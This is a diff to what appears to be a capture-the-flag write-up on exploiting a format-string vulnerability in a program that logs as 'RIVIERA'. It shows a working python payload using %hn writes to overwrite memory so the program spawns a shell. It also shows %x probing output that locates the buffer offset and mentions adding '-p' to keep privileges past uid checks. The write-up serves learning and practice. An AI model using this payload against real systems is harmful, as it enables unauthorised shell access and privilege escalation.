@@ -25,6 +25,12 @@ we've managed to do that with the following payload:
 ```bash
 python3 -c 'import sys,struct; sys.stdout.buffer.write(b"sh;#%34636x%10$hn%28789x%11$hn\n" + b"\x10\x40\x40\x00\x00\x00\x00\x00\x12\x40\x40\x00\x00\x00\x00\x00" + b"\n")' > /tmp/t
 ```
+We can find that msg buffer is located at offset 10 byt doing this:
+```shell
+[RIVIERA] Tag: %x %x %x %x %x %x %x %x %x %x 
+[RIVIERA] Message: AAAABBBBCCCC
+[RIVIERA] [0] tag=ffffdfb0 404080 0 75 0 0 403e00 ffffe2a0 401533 41414141 msg=AAAABBBBCCCC
+```
 
 it worked, but we needed a way to add `-p` to the shell spawn in order to avoid security check on uids. Sadly the buffer size was only 32 chars and we did not have the space to add other characters. 
 
